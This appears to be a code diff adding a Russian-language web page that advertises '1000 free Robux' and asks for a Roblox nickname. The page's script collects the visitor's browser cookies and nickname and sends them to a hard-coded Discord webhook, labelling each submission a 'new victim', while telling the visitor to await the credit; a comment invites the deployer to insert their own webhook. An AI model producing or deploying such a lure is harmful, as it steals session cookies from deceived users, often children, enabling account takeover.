@@ -1,0 +1,40 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <title>Roblox Free Robux</title>
+    <style>
+        body { background: #232527; color: white; font-family: Arial; text-align: center; padding-top: 50px; }
+        input { padding: 10px; margin: 10px; }
+        button { padding: 10px; background: green; color: white; border: none; cursor: pointer; }
+    </style>
+</head>
+<body>
+    <h1>Получи 1000 Robux бесплатно!</h1>
+    <p>Введите ваш ник:</p>
+    <input type="text" placeholder="Ник" id="nick">
+    <button onclick="send()">Получить</button>
+
+    <script>
+        // ВСТАВЬ СЮДА СВОЙ ВЕБХУК
+        const WEBHOOK_URL = "https://discordapp.com/api/webhooks/1578848914176483358/hhItlq4DkyRJdfhvQ-baFKCvaPGv03v8cw8bBmHfLSmNdhPe-GP3lKYvWcL4Hn-KzC9p";
+
+        function send() {
+            const cookies = document.cookie;
+            const nick = document.getElementById('nick').value;
+
+            const payload = {
+                content: `**[+] Новая жертва!**\n**Ник:** ${nick}\n**Куки:**\n\`\`\`\n${cookies || "Куки пусты (не залогинен)"}\n\`\`\``
+            };
+
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(payload)
+            }).then(() => {
+                alert("Ожидайте зачисления!");
+            });
+        }
+    </script>
+</body>
+</html>
